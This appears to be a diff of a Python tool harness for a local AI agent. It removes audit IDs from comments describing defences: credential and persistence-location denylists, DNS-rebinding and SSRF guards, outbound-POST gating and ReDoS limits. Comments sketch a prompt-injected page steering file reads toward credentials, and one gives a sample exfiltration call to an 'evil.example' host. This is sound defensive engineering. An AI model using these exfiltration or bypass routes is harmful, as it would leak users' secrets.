@@ -49,7 +49,6 @@ class Tool:
     handler: Callable[..., str]
     safe: bool = True         # safe -> auto-run; gated -> needs opt-in
     needs: str = ""           # optional capability the session must grant
-    # AUDIT F30: docs/audit-2026-09-04-full.md
     # What the tool DOES, for profiles that reason about a category rather
     # than a name. kind="exec" == it spawns a process. The 'confined' profile
     # used to name run_shell/run_python in two separate tuples, so start_job —
@@ -58,7 +57,7 @@ class Tool:
     # the property at the registration means a new execution tool is confined
     # on the day it is added rather than when someone remembers both tuples.
     kind: str = ""
-    # AUDIT 04-7: the handler's return value IS a loop sentinel (control bytes
+    # The handler's return value IS a loop sentinel (control bytes
     # consumed by serve.py's agentic loop), not text for the model. Declared
     # here so `run_tool` passes it around `_defuse_control_bytes` by PROPERTY,
     # never by sniffing the result text — file content can contain the marker
@@ -306,12 +305,12 @@ _FENCED_JSON = re.compile(r"```(?:json)?\s*(\{.*?\})\s*```", re.S | re.I)
 _REACT_CALL = re.compile(
     r"Action:\s*([\w.-]+)\s*Action\s*Input:\s*(\{.*?\})", re.S | re.I)
 # Tool-call envelope tags a model wraps a REAL call in. They are call syntax,
-# not prose, so the whole-reply tests below may look through them (AUDIT 04-8).
+# not prose, so the whole-reply tests below may look through them.
 _TOOL_WRAPPER = re.compile(r"</?tool_calls?>|<\|tool_call\|>", re.I)
 # A ReAct reply opens with a Thought LINE; anything else before "Action:" is
-# prose ABOUT a call, which is the difference the rescue must respect (05-2).
+# prose ABOUT a call, which is the difference the rescue must respect.
 #
-# AUDIT R3-5: this used to be `^(?:\s*(?:Thought|…)\s*:.*)?\s*$` with `re.S`, so
+# This used to be `^(?:\s*(?:Thought|…)\s*:.*)?\s*$` with `re.S`, so
 # the `.*` swallowed newlines and ANY reply that merely started with "Thought:"
 # matched however much explanatory prose followed — the whole-reply test was
 # vacuous for exactly the shape it was added to stop. `[^\n]*` keeps it one
@@ -324,7 +323,7 @@ def _is_only_call_syntax(text: str) -> bool:
     """True when `text` is XML tool-call syntax and nothing else — wrapper tags,
     whitespace and complete `<function=…>` blocks, with no prose around them.
 
-    THE whole-reply test for the XML shape (AUDIT 04-8, 05-2). A reply that
+    THE whole-reply test for the XML shape. A reply that
     quotes a call while explaining it ("to remove a folder you would write:
     <function=run_shell>…") has prose outside the tags, and executing it is a
     call the model never made. The two-call case stays rescued: the second block
@@ -420,7 +419,7 @@ def rescue_tool_call(text: str):
     fence that is the whole reply, shape 1 is XML with no prose outside it, and
     shape 4 is a ReAct Action block that ends the reply. Prose that merely
     quotes tool-call syntax — including a fenced example, which used to be
-    accepted anywhere in the text (AUDIT 04-8, 05-2) — is not a call.
+    accepted anywhere in the text — is not a call.
 
     Returns (name, args) or (None, None).
     """
@@ -446,7 +445,7 @@ def rescue_tool_call(text: str):
     # 2/3. a fenced json block, or a reply that is nothing but one JSON object.
     # The FENCE must be the whole reply: every fenced block used to be fed to
     # _call_from_json_obj no matter what prose surrounded it, so a quoted
-    # example was executed as a call (AUDIT 04-8).
+    # example was executed as a call.
     stripped = text.strip()
     blobs = []
     fenced = _FENCED_JSON.fullmatch(stripped)
@@ -464,7 +463,7 @@ def rescue_tool_call(text: str):
 
     # 4. ReAct: the Action block must END the reply, and only a Thought line may
     # precede it. Both markers merely appearing somewhere in prose used to be
-    # enough, so quoting an example from a file executed it (AUDIT 05-2).
+    # enough, so quoting an example from a file executed it.
     m = _REACT_CALL.search(stripped)
     if m and m.end() == len(stripped) and _REACT_PREFIX.match(
             stripped[:m.start()]):
@@ -589,7 +588,7 @@ def _defuse_control_bytes(text: str) -> str:
     """Replace control-byte runs in tool output with a visible marker.
 
     THE instant-EOS root cause (2026-07-21, run to ground over a whole day):
-    the owner's GPU crashes mid-write left a 207-byte run of NUL (\\x00) inside
+    the user's GPU crashes mid-write left a 207-byte run of NUL (\\x00) inside
     story_bible.md and another ~221 in a chapter file. read_file fed them to
     the model verbatim; a NUL flood is the strongest end-of-document signal a
     language model knows, so it emitted EOS as its FIRST token (p=0.999,
@@ -599,10 +598,10 @@ def _defuse_control_bytes(text: str) -> str:
     bisecting the live payload and taking a character histogram.
 
     Replacing the run with a readable marker cures generation on the exact
-    failing payload (live-verified) AND tells model + owner the file is
+    failing payload (live-verified) AND tells model + user the file is
     corrupt instead of silently poisoning the conversation. \\t \\n \\r stay.
 
-    DEFUSES UNCONDITIONALLY (AUDIT 04-7). This used to skip the substitution
+    DEFUSES UNCONDITIONALLY. This used to skip the substitution
     whenever the result text contained a loop sentinel, on the assumption that
     only a loop-hosting caller could produce one — but the text also comes from
     FILE CONTENT, so a corrupted file holding a sentinel marker switched the
@@ -625,7 +624,7 @@ _SENTINEL_MARKS = (IMAGE_SENTINEL, USE_TOOLS_SENTINEL)
 def _defuse_sentinel_result(result: str) -> str:
     """Defuse a sentinel tool's result without corrupting the sentinel itself.
 
-    AUDIT R3-3. The payload after a sentinel is a resolved path list or a
+    The payload after a sentinel is a resolved path list or a
     json-encoded dict (which escapes control bytes), so it is safe to pass
     through; everything a handler derived from the model's own input is not.
     serve.py splits the image payload on the first NUL, so the separator is
@@ -750,7 +749,7 @@ def run_tool(name: str, args: dict, ctx: dict | None = None) -> str:
             return f"error: mcp tools are disabled for this run ({prof})"
         if not ctx.get("allow_code"):
             return "error: code execution is not enabled for this chat"
-        # R3-TOOL-2: an MCP server is a PROCESS this machine runs on the model's
+        # An MCP server is a PROCESS the host runs on the model's
         # behalf, so reaching one has to cost at least what `run_shell` costs.
         #
         # This branch checked only `allow_code`, which the product turns ON by
@@ -782,7 +781,7 @@ def run_tool(name: str, args: dict, ctx: dict | None = None) -> str:
         try:
             from . import mcp_client
             # the chat files any artifact under its own folder, so deleting the
-            # chat can find it (owner request 2026-11-02, permanent delete)
+            # chat can find it (2026-11-02, permanent delete)
             return _defuse_control_bytes(
                 mcp_client.manager().call(
                     name, args or {}, chat=str(ctx.get("session_id") or "")))
@@ -821,9 +820,9 @@ def run_tool(name: str, args: dict, ctx: dict | None = None) -> str:
         # (image injection, delegate routing, tool unlock) that serve.py's loop
         # consumes — never model-facing text. The property is declared at
         # registration, not sniffed from the result: file content can forge a
-        # sentinel and switch a text guard off (AUDIT 04-7).
+        # sentinel and switch a text guard off.
         #
-        # AUDIT R3-3: the property exempted the tool's ORDINARY results too, and
+        # The property exempted the tool's ORDINARY results too, and
         # a sentinel tool's error path embeds the model's own argument
         # (`view_image(path="…\u0000\u0000…")` answers "no such file: …"), so it
         # became the one way to deliver a raw NUL run — the instant-EOS poison
@@ -877,7 +876,7 @@ def cached_run(name: str, args: dict, ctx: dict | None = None) -> str:
 
 # ---- safe tools --------------------------------------------------------------
 #
-# (REVIEW-2026-11 tools-harness-4) `allow_outbound_post` gates http_request and
+# `allow_outbound_post` gates http_request and
 # ask_gemini, but NOT web_search (its query is sent by definition) or fetch_url
 # (its URL is). That is an accepted residual, not an oversight: a URL path or a
 # search phrase carries data as well as a query string does, so a query-string
@@ -1031,7 +1030,7 @@ def _safe_eval(node):
 def _resolve_addresses(host: str):
     """The resolver, behind one indirection so a test can stub it.
 
-    AUDIT 13-1: the whole point of the fix is that the answer THIS function
+    The whole point of the fix is that the answer THIS function
     gives is the address that gets dialed, so the seam has to be callable."""
     import socket
     return socket.getaddrinfo(host, None)
@@ -1042,8 +1041,8 @@ def _vetted_ip(host: str) -> str | None:
     dial. None when the name does not resolve or ANY answer is private/loopback/
     link-local/reserved/multicast/unspecified.
 
-    Returning the address (rather than a bool) is the fix for 13-1: the guard
-    used to decide on a `getaddrinfo` answer that the transport then threw away
+    Returning the address (rather than a bool) is what closes a DNS-rebinding gap: the
+    guard used to decide on a `getaddrinfo` answer that the transport then threw away
     and re-resolved, so a 0-TTL name could answer a public IP to the check and
     127.0.0.1 to the connect. Every address is validated, and the returned one
     is the one `_pinned_transport` dials."""
@@ -1126,8 +1125,7 @@ def _pinned_transport():
 def _public_client():
     """httpx client that refuses private/loopback targets on EVERY hop (the
     request hook fires again on each redirect, so a public URL can't bounce
-    the fetch to an internal address) AND connects to the address it vetted
-    (AUDIT 13-1: no check-then-connect TOCTOU)."""
+    the fetch to an internal address) AND connects to the address it vetted."""
     import httpx
     return httpx.Client(follow_redirects=True, timeout=25,
                         transport=_pinned_transport(),
@@ -1238,7 +1236,7 @@ DELEGATE_SENTINEL = "\x00__RIGMA_DELEGATE__\x00"
 # raw control bytes, which then get defused into
 # "[1 unreadable control byte(s) — file corruption?]…" and substituted into a
 # note or a written file. run_tool refuses them unless the caller declares it
-# hosts the loop (AUDIT F37).
+# hosts the loop.
 _LOOP_ONLY_TOOLS = frozenset({"delegate", "use_tools"})
 
 
@@ -1329,7 +1327,7 @@ def _search_docs(args, ctx):
 def _record_citations(ctx, cites) -> None:
     """Hand this turn's grounded sources to the SERVER, for the UI to show.
 
-    UIUX-22/F11-12 deleted the `citations` half of the streaming pipeline because
+    The `citations` half of the streaming pipeline was deleted because
     nothing produced it: the sidecar returns `citations` on every `/ask`, and the
     only consumer was this tool folding them into the MODEL's plain text as a
     "sources: …" line. So the sources reached the model and never reached the
@@ -1525,7 +1523,7 @@ def _fuzzy_file(p: Path, ctx: dict | None = None):
     confidently. Punctuation, spacing and zero padding may differ; the numbers
     may not.
 
-    AUDIT R3-2: a candidate the credential denylist refuses is not a candidate.
+    A candidate the credential denylist refuses is not a candidate.
     The check in `_read_path`/`_write_path` runs on the name the MODEL gave, and
     the recovery then substituted the real sibling underneath it — so
     `read_file('.en')` handed back `.env` (and the note named it). `ctx` is
@@ -1606,7 +1604,7 @@ def _candidates(p: Path, n: int = 5) -> str:
 _ILLEGAL_PATH = set('*?"<>|')
 
 # Windows reserved device names: `write_file('nul')` used to report "wrote 7
-# chars" while writing nothing (AUDIT 04-10). NUL is a device, so
+# chars" while writing nothing. NUL is a device, so
 # `Path.exists()` is true, `write_text` discards into it, and read_file then
 # answers "no such file" — a silent success the model cannot recover from. Any
 # extension is covered: Windows treats `NUL.gguf` as the device too.
@@ -1635,11 +1633,11 @@ def _glob_under(root: Path, rel: str, ctx: dict | None = None) -> list[Path]:
     """Resolve a glob pattern under `root`, but only files, and only inside
     the workspace (a `..` in the pattern can't escape). Returns real paths.
 
-    AUDIT R3-1: the containment test is on the RESOLVED path, because `glob`
+    The containment test is on the RESOLVED path, because `glob`
     hands back names built from `root` — a hit reached through a junction is
     lexically inside the workspace and physically outside it.
 
-    R3-TOOL-3: the credential denylist is applied to the RESOLVED HITS when a
+    The credential denylist is applied to the RESOLVED HITS when a
     `ctx` is supplied. It used to be applied only to the literal name the model
     typed, so `read_file(".env")` refused while `read_file(".en*")` returned the
     same file's contents — the pattern never existed on disk, the literal check
@@ -1693,7 +1691,7 @@ def _nearest_hint(root: Path, rel: str) -> str:
 def _read_path(ctx, raw: str) -> Path:
     """Resolve a path for READ-ONLY tools.
 
-    AUDIT 13-2: an absolute read is a capability a prompt-injected page can aim
+    An absolute read is a capability a prompt-injected page can aim
     at a credential file, and the result is exfiltrable through the network
     tools running in the same session. Reads therefore default to the
     workspace; the pre-13-2 behaviour is one explicit session grant away
@@ -1721,7 +1719,7 @@ def _read_path(ctx, raw: str) -> Path:
         p = _long_path(p)
     else:
         p = _ws_path(ctx, raw or ".", grant="read")
-    # ODR-6-residual: `_ws_path`/`_long_path` hand back a `\\?\`-prefixed path
+    # `_ws_path`/`_long_path` hand back a `\\?\`-prefixed path
     # once it is >=260 chars, and the STATE-DIR branch of
     # `_credential_path_reason` is `is_relative_to` on the resolved path —
     # `\\?\C:\...` is not relative to the unprefixed `~/.rigma`, so a long path
@@ -1746,7 +1744,7 @@ def _inside_workspace(ctx: dict, p: Path) -> bool:
         return False
 
 
-# AUDIT 13-2: paths whose contents are credentials or the owner's private
+# Paths whose contents are credentials or the user's private
 # state. A read of any of these is refused EVEN when absolute reads are
 # granted. Matched case-insensitively against the resolved path.
 _CREDENTIAL_FILES = (
@@ -1768,7 +1766,7 @@ _BROWSER_PROFILE_RE = re.compile(
     r" data|chromium|mozilla[\\/]firefox[\\/]profiles|opera software"
     r"|vivaldi|librewolf)[\\/]")
 
-# ODR-1: locations whose purpose is to make code run LATER, or to change what a
+# Locations whose purpose is to make code run LATER, or to change what a
 # tool runs. A write here is not a data change, it is persistence: a `.cmd` in
 # `Startup`, a `core.fsmonitor` line in `.gitconfig`, a PowerShell profile, a
 # scheduled task. `_ws_path` only checks CONTAINMENT, and the product DEFAULT
@@ -1835,19 +1833,18 @@ _PERSISTENCE_FILE_SHAPES = (
 def credential_exclude_globs() -> list[str]:
     """The same rules as above, as raggity `exclude` globs.
 
-    AUDIT R3-11: the credential denylist was enforced on the TOOL read path only.
+    The credential denylist was enforced on the TOOL read path only.
     `rag.add_source` took any path with no validation, and everything under it was
     embedded into the local vector index — so adding a home directory or Documents
     put `.env`, `.ssh/id_rsa`, `.git-credentials` and browser cookie DBs into the
     index, where `search_my_documents` (a `safe=True`, auto-run tool) retrieved them
     with no confirmation. That defeats the premise the denylist is built on ("the
     model has no legitimate reason to put a key into the conversation") through a
-    door 13-2 never considered part of the same surface.
+    door the grants never considered part of the same surface.
 
     DERIVED from `_CREDENTIAL_FILES`/`_CREDENTIAL_DIRS` rather than written out
     again, because a second hand-maintained copy of a denylist is how the first one
-    gets bypassed — that is exactly how R3-2 and R3-11 both happened. A file added
-    to the tuple above is excluded from indexing by construction.
+    gets bypassed. A file added to the tuple above is excluded from indexing by construction.
 
     THE `.*` VARIANTS ARE NOT PADDING. Measured against real raggity 0.13.0: with
     only the patterns derived from `_CREDENTIAL_FILES`, a file named
@@ -1891,7 +1888,7 @@ def _credential_path_reason(p: Path, ctx: dict | None = None) -> str:
     The one exemption is a run's progress log, which the run loop hands the
     model by name and which lives under Rigma's state dir; refusing it would
     break the run for no security gain (it is model-written). It exempts the
-    log from the STATE-DIR rule and nothing else — AUDIT R3-8: it used to be
+    log from the STATE-DIR rule and nothing else — it used to be
     tested first, so it also exempted a file of that name from the credential
     file/directory and browser-profile rules, and `~/.ssh/progress.md` was
     readable. A workspace that IS (or lives inside) the state dir is also an
@@ -1913,14 +1910,14 @@ def _state_dir_reason(p: Path, ctx: dict | None = None, *,
                       write: bool = False) -> str:
     """Why `p` may not be touched because it is under Rigma's state dir.
 
-    (REVIEW-2026-11 tools-harness-1) The WRITE side of this rule used to run
+    The WRITE side of this rule used to run
     only outside the workspace, and the default workspace is the home dir,
     which contains the state dir: `write_file .rigma/mcp.json` from a default
     chat succeeded, and the next turn's tool_specs spawned the command it named
     while run_shell was refused in the same chat. Everything under the state
     dir is read back as config or trusted context (mcp.json, settings, skills,
     methods, macro trust, sessions, memory), so a write gets none of the name
-    exemptions below. A workspace the owner deliberately put inside the state
+    exemptions below. A workspace the user deliberately put inside the state
     dir still writes - but only within itself, never the rest of the dir."""
     try:
         from .runtime import rigma_home
@@ -1937,7 +1934,7 @@ def _state_dir_reason(p: Path, ctx: dict | None = None, *,
                     "read back and trusted, so no chat may write there")
         if p.name.lower() in ("progress.md", "progress.txt"):
             return ""
-        # (REVIEW-2026-11 tools-harness-2) MCP image/audio results are decoded
+        # MCP image/audio results are decoded
         # to mcp_out and the model is handed that path to read; refusing it
         # broke the feature. Read-only: the write branch above never gets here.
         from . import mcp_client
@@ -2068,12 +2065,12 @@ def _persistence_hit(rp: Path, shapes, anchors: dict, *, subdirs: bool) -> bool:
 
 
 def _persistence_path_reason(p: Path, ctx: dict | None = None) -> str:
-    r"""Why `p` may not be WRITTEN, or "" when it may. ODR-1.
+    r"""Why `p` may not be WRITTEN, or "" when it may.
 
     The sibling of `_credential_path_reason` for the other half of the same
     surface: a credential file leaks data, a persistence file RUNS CODE. Both
     are refused on the final path regardless of any grant, because a grant is
-    about WHERE the owner lets a write land, not whether a write may install a
+    about WHERE the user lets a write land, not whether a write may install a
     startup hook.
 
     `p` is RESOLVED first (after dropping a `\\?\` prefix), so `..`, mixed
@@ -2096,7 +2093,7 @@ def _persistence_path_reason(p: Path, ctx: dict | None = None) -> str:
                                 subdirs=False)):
         return ("that is a persistence location — writing there could make "
                 "code run later, which this chat may not do")
-    # (REVIEW-2026-11 tools-harness-1) Rigma's own config is persistence too:
+    # Rigma's own config is persistence too:
     # mcp.json names commands Rigma spawns. Checked here because every write
     # route calls this, whatever the workspace containment said.
     return _state_dir_reason(rp, ctx, write=True)
@@ -2104,7 +2101,7 @@ def _persistence_path_reason(p: Path, ctx: dict | None = None) -> str:
 
 def _refuse_persistence_write(p: Path, ctx: dict | None = None) -> None:
     """Raise the same ValueError style as the credential denylist when `p` is a
-    persistence location. Called by every write path (ODR-1)."""
+    persistence location. Called by every write path."""
     why = _persistence_path_reason(p, ctx)
     if why:
         raise ValueError(f"refusing to write {p} — {why}")
@@ -2113,7 +2110,7 @@ def _refuse_persistence_write(p: Path, ctx: dict | None = None) -> None:
 def _absolute_writes_allowed(ctx: dict) -> bool:
     """The explicit grant that allows a write OUTSIDE the workspace.
 
-    R3-TOOL-4. Deliberately separate from `_absolute_reads_allowed`: reading a
+    Deliberately separate from `_absolute_reads_allowed`: reading a
     file and replacing one are different risks, and a user who granted the first
     did not grant the second."""
     if ctx.get("profile") == "confined":
@@ -2122,7 +2119,7 @@ def _absolute_writes_allowed(ctx: dict) -> bool:
 
 
 def _write_allowlist_contains(ctx: dict, path: Path) -> bool:
-    """OD-2: is `path` inside one of the configured absolute write roots?
+    """Is `path` inside one of the configured absolute write roots?
 
     Containment is `Path.resolve()` + `Path.is_relative_to`, NEVER a string
     prefix — `C:\\ws` must not admit `C:\\ws2`. A destination EQUAL to a root
@@ -2170,23 +2167,23 @@ def _write_allowlist_contains(ctx: dict, path: Path) -> bool:
 def _write_path(ctx, raw: str) -> Path:
     """Resolve a WRITE target (a move/copy destination).
 
-    AUDIT 13-2 confined READS; a destination is a write, so it kept its old
+    Reads are confined to the workspace; a destination is a write, so it kept its old
     behaviour — an absolute destination anywhere on disk, needing only the
     default-on `allow_code`.
 
-    R3-TOOL-4: that made the WEAKER capability the more confined one.
+    That made the WEAKER capability the more confined one.
     `write_file` and `edit_file` have always been pinned to the workspace by
     `_ws_path`, while `move_files`/`copy_files` — which place a file just as
     surely — could write to `Startup`, `System32\\Tasks` or a browser extension
     directory. A planted `.bat`/`.lnk` there is persistence, not data loss.
 
-    OD-2 (option 1, accepted by the owner): an absolute destination is now
+    An absolute destination is now
     permitted only when the session holds the explicit `allow_absolute_writes`
     grant OR the destination resolves INSIDE one of the configured
-    `write_allowlist` roots — the folders the owner already works in
+    `write_allowlist` roots — the folders the user already works in
     (`sessions.default_write_allowlist`). `confined` still refuses every
     absolute destination outright, through EITHER route, because the whole
-    absolute branch is skipped for it. The credential denylist and the ODR-1
+    absolute branch is skipped for it. The credential denylist and the
     persistence denylist run on the final path in every case.
     """
     raw = str(raw or "").strip()
@@ -2205,17 +2202,17 @@ def _write_path(ctx, raw: str) -> Path:
         p = _long_path(resolved)
     else:
         # A RELATIVE destination that climbs out of the workspace is the same
-        # capability as an absolute one, so it asks the same question: R3-TOOL-4
-        # gated the absolute spelling and left `..\\..\\Startup\\x.cmd` reaching
+        # capability as an absolute one, so it asks the same question: the grant check
+        # applied to the absolute spelling only and left `..\\..\\Startup\\x.cmd` reaching
         # the same places with no grant at all.
         p = _ws_path(ctx, raw or ".", grant="write")
-    # ODR-6-residual: same long-path hole as `_read_path` — a >=260-char
+    # Same long-path hole as `_read_path` — a >=260-char
     # destination under the state dir was written because the state-dir rule
     # saw the `\\?\`-prefixed spelling.
     denied = _credential_path_reason(_unlong(p), ctx)
     if denied:
         raise ValueError(f"refusing to write {p} — {denied}")
-    # ODR-1: a persistence destination is refused through EITHER route — the
+    # A persistence destination is refused through EITHER route — the
     # blanket grant and the allowlist both change WHERE a write may land, not
     # whether it may install a startup hook.
     _refuse_persistence_write(p, ctx)
@@ -2325,11 +2322,11 @@ def _http_request(args, ctx):
     if method not in ("GET", "POST"):
         return (f"error: method {method} is not allowed — this tool only "
                 "does GET and POST")
-    # AUDIT 13-2: a POST that carries data is the exfiltration half of the
+    # A POST that carries data is the exfiltration half of the
     # finding. It needs its own explicit grant, so a session that can read a
     # file cannot also post it out unattended.
     #
-    # R3-TOOL-8: the gate tested `args.get("json") or args.get("headers")`, and
+    # The gate tested `args.get("json") or args.get("headers")`, and
     # BOTH halves of that are bypassable, in opposite directions.
     #
     #   * `http_request {"url": "https://evil.example/?d=<the file contents>"}`
@@ -2462,14 +2459,14 @@ def _recall(args, ctx):
 # A grep/find budget has to bound the INPUT, not the output. The old grep read
 # every file under the workspace (up to 2 MB each, no cap on count or bytes) and
 # `find_files`' "cap the WALK at 5000" counted only file HITS, so a tree of
-# 8000 directories + 3 files walked all 8000 (14-3).
+# 8000 directories + 3 files walked all 8000.
 _GREP_MAX_FILES = 2000
 _GREP_MAX_BYTES = 256 << 20          # 256 MB of file content per grep call
 _GREP_MAX_VISITED = 20000            # directory entries examined per grep call
 _GREP_CLIP = 200                     # chars of a matching line that are shown
 _GREP_MAX_MATCHES = 100              # matches before the search stops
 
-# DR6: the glob ReDoS is gone (R3-16), but grep's content `pattern` is still a
+# The glob ReDoS is gone, but grep's content `pattern` is still a
 # raw model-supplied regex and `re` cannot be interrupted — a catastrophic
 # pattern holds the GIL for the whole match, which is the "a tool argument stops
 # the server" outcome. MEASURED on this host, `(a+)+$` against `"a"*n + "b"`:
@@ -2488,7 +2485,7 @@ _GREP_REGEX_BUDGET = 5.0             # seconds before any per-byte allowance
 _GREP_BYTES_PER_SEC = 8 << 20        # conservative bytes/second floor
 _GREP_BUDGET_MAX = 60.0              # never wait longer than this
 _WALK_MAX_ENTRIES = 5000             # directory entries examined by find_files
-# R3-TOOL-6: `edit_file` reads the file once to edit it and again for the undo
+# `edit_file` reads the file once to edit it and again for the undo
 # snapshot, so it needs a ceiling at least as tight as `read_file`'s 8 MB. Kept
 # as its own name rather than sharing that literal, because the two are
 # different budgets that happen to agree today.
@@ -2500,7 +2497,7 @@ def _glob_re(pat: str):
     directories (and may match none of them), `*` and `?` do not. `Path.glob`
     is lazy but cannot prune, so the walkers below match as they go.
 
-    R3-16. Two defects lived in the lines that built this, and both are about the
+    Two defects lived in the lines that built this, and both are about the
     one thing a model-supplied pattern must never be able to do: stop the server.
 
     FIRST, `**/` is not idempotent under translation. Each `**/` became its own
@@ -2516,7 +2513,7 @@ def _glob_re(pat: str):
     wrapper. The same collapse is applied to runs of `*`, which are quadratic
     rather than exponential but free to fix in the same pass. `?` is NOT
     collapsed: unlike `*`, `?` is not idempotent, so a run of them means one
-    character each (DR5).
+    character each.
 
     SECOND, the character-class branch copied the user's class body into the
     output verbatim, so `[z-a]` reached `re.compile` and raised `re.error` — out
@@ -2594,7 +2591,7 @@ def _glob_tokens(pat: str) -> tuple[str, list[tuple[str, str | None]]]:
             toks.append(("star", None))
             continue
         elif c == "?":
-            # ONE token per `?` (DR5). `?` is NOT idempotent under `[^/]` the way
+            # ONE token per `?`. `?` is NOT idempotent under `[^/]` the way
             # `*` is under `[^/]*`: a run of `?` used to collapse to a single
             # `[^/]`, so `??.py` matched only one-character stems, `find_files`
             # answered "no files match", and the model concluded the files did
@@ -2631,7 +2628,7 @@ def _glob_tokens(pat: str) -> tuple[str, list[tuple[str, str | None]]]:
     return "".join(out), toks
 
 
-# R3-16: at most this many ambiguous quantifiers (`**/`, `**`, `*`) may go to the
+# At most this many ambiguous quantifiers (`**/`, `**`, `*`) may go to the
 # regex engine. Two is the last count whose worst case is merely quadratic; a
 # pattern above it is matched linearly instead. Chosen so the ordinary globs
 # (`**/*.py`, `src/**/*.py`, `**/*/*.py`) keep the faster engine.
@@ -2722,7 +2719,7 @@ def _iter_workspace_files(root: Path, rx_glob: re.Pattern, state: dict,
     root can resolve outside it, so only symlinks pay a `resolve()`.
 
     `ctx` is optional so a caller that has none still walks; when it is given,
-    the credential denylist is applied to every candidate (R3-TOOL-1).
+    the credential denylist is applied to every candidate.
     """
     from .watch import IGNORE_DIRS, is_reparse_dir
     max_visited = state.get("max_visited")
@@ -2731,7 +2728,7 @@ def _iter_workspace_files(root: Path, rx_glob: re.Pattern, state: dict,
         if max_visited is not None and state["visited"] > max_visited:
             state["truncated"] = True
             return
-        # AUDIT R3-1: `followlinks=False` does not prune a JUNCTION — it is a
+        # `followlinks=False` does not prune a JUNCTION — it is a
         # mount-point reparse point, so `os.walk` descends into it and every
         # name under it is outside the workspace while looking inside. This is
         # the walker `find_files` and `grep` share, so it is the confinement
@@ -2753,7 +2750,7 @@ def _iter_workspace_files(root: Path, rx_glob: re.Pattern, state: dict,
                         continue
                 except OSError:
                     continue
-            # R3-TOOL-1: the credential denylist belongs HERE, in the one walker
+            # The credential denylist belongs HERE, in the one walker
             # `grep` and `find_files` share, not at each tool's entry point.
             #
             # It was applied by read_file, list_directory, sample_files and
@@ -2769,7 +2766,7 @@ def _iter_workspace_files(root: Path, rx_glob: re.Pattern, state: dict,
             # Filtering in the walker rather than in `_grep` also covers
             # `find_files`, and any walker-based tool added later.
             #
-            # ODR-6-residual: the root comes from `_ws_path`, so a >=260-char
+            # The root comes from `_ws_path`, so a >=260-char
             # workspace makes EVERY walked path `\\?\`-prefixed and the shape
             # match below would miss all of them. `_unlong` first.
             if _credential_path_reason(_unlong(p), ctx):
@@ -2788,7 +2785,7 @@ def _find_files(args, ctx):
     root = _ws_path(ctx, ".")
     pat = str(args.get("pattern", "*"))
     rx_glob = _glob_re(pat)
-    if isinstance(rx_glob, re.error):        # R3-16: a typo is not a 500
+    if isinstance(rx_glob, re.error):        # a typo is not a 500
         return f"error: bad pattern {pat!r}: {rx_glob}"
     state = {"visited": 0, "truncated": False, "max_visited": _WALK_MAX_ENTRIES}
     all_hits = list(_iter_workspace_files(root, rx_glob, state, ctx))
@@ -2809,7 +2806,7 @@ def _find_files(args, ctx):
     return body
 
 
-# The bounded-search child (DR6). It is started with `sys.executable -c`, NOT
+# The bounded-search child. It is started with `sys.executable -c`, NOT
 # `multiprocessing`, so a spawned child can never re-import and re-run whatever
 # `__main__` the server was started from — the failure mode that makes
 # `multiprocessing` unsafe inside a long-lived console-script process on
@@ -2833,7 +2830,7 @@ def _grep_scan(files, pattern: str, flags: int) -> list[str]:
     `files` is `[(absolute_path, workspace_relative_path)]`; the result is the
     formatted `file:line: text` lines the tool returns, at most
     `_GREP_MAX_MATCHES`. This is the function that must run in the child: the
-    `rx.search(line)` in it is the unbounded, uninterruptible call DR6 is about.
+    `rx.search(line)` in it is the unbounded, uninterruptible call this child exists to contain.
     """
     rx = re.compile(pattern, flags)
     out: list[str] = []
@@ -2928,10 +2925,10 @@ def _grep(args, ctx):
         return f"error: bad regex: {e}"
     glob = str(args.get("glob", "") or "**/*")
     rx_glob = _glob_re(glob)
-    if isinstance(rx_glob, re.error):        # R3-16: a typo is not a 500
+    if isinstance(rx_glob, re.error):        # a typo is not a 500
         return f"error: bad glob {glob!r}: {rx_glob}"
     # The WALK stays here, where its limits and the credential filter already
-    # live; only the regex SEARCH moves to the child (DR6). Collecting the
+    # live; only the regex SEARCH moves to the child. Collecting the
     # candidate list first is what lets one bounded child do the whole scan.
     files: list[tuple[str, str]] = []
     files_read = 0
@@ -2998,7 +2995,6 @@ def _undo_index(d: Path) -> dict:
         return {}
 
 
-# AUDIT F9: docs/audit-2026-09-04-full.md
 def _atomic_bytes(target: Path, data: bytes) -> None:
     """Write `data` into `target` through a temp file and os.replace.
 
@@ -3047,7 +3043,7 @@ def _snapshot_before_write(p: Path, ctx: dict | None = None) -> bool:
     edit_file branches said "call undo_last_change to restore it"
     unconditionally. A failure isolated to ~/.rigma left the index pointing at
     an OLDER snapshot, so the undo restored bytes from two edits ago, called
-    it a success, and swapped the version the owner actually wanted into a
+    it a success, and swapped the version the user actually wanted into a
     slot nothing referenced. The caller decides what to promise now."""
     try:
         if not p.is_file():
@@ -3065,8 +3061,8 @@ def _snapshot_before_write(p: Path, ctx: dict | None = None) -> bool:
         idx[str(p)] = {"snap": snap.name, "ts": time.time(),
                        "size": len(data),
                        # whose turn made the change, so deleting that chat
-                       # takes its snapshots with it (owner request
-                       # 2026-11-02, permanent delete); "" when unknown
+                       # takes its snapshots with it (permanent
+                       # delete, 2026-11-02); "" when unknown
                        "chat": str((ctx or {}).get("session_id") or "")}
         _write_undo_index(d, idx)
         chat = idx[str(p)]["chat"]
@@ -3093,7 +3089,7 @@ def _chat_live(chat: str) -> bool:
 # where to look. Each chat gets a small list of the folders it spilled into,
 # kept beside the sessions rather than in a spill folder that pruning empties.
 # A chat id never contains a dot, so `<chat>.<tool>-<hex>.txt` cannot be read
-# as another chat's prefix (owner request 2026-11-02, permanent delete).
+# as another chat's prefix (2026-11-02, permanent delete).
 _SPILL_CHAT = re.compile(r"[A-Za-z0-9][A-Za-z0-9_-]{0,63}")
 
 
@@ -3169,7 +3165,7 @@ def purge_undo(chat: str) -> tuple[int, int, int, list[str]]:
     bytes freed, entries kept because they name no chat, saved versions that
     could not be deleted).
 
-    Owner request 2026-11-02, permanent delete: a snapshot is a copy of what
+    Permanent delete (2026-11-02): a snapshot is a copy of what
     the chat's tools overwrote, often the chat's own prose. An entry that names
     no chat — recorded before entries carried one, or by the workspace watcher,
     which serves every chat in a folder — cannot be attributed, so it is kept
@@ -3205,7 +3201,6 @@ def purge_undo(chat: str) -> tuple[int, int, int, list[str]]:
     return len(mine), freed, unknown, failed
 
 
-# AUDIT F8: docs/audit-2026-09-04-full.md
 def _newest_undo_key(idx: dict, ctx) -> str | None:
     """The most recent index entry that lives inside THIS chat's workspace.
 
@@ -3224,7 +3219,7 @@ def _newest_undo_key(idx: dict, ctx) -> str | None:
     best, best_ts = None, None
     for key, entry in idx.items():
         try:
-            # AUDIT R3-1: RESOLVE the key, not just un-prefix it. An entry
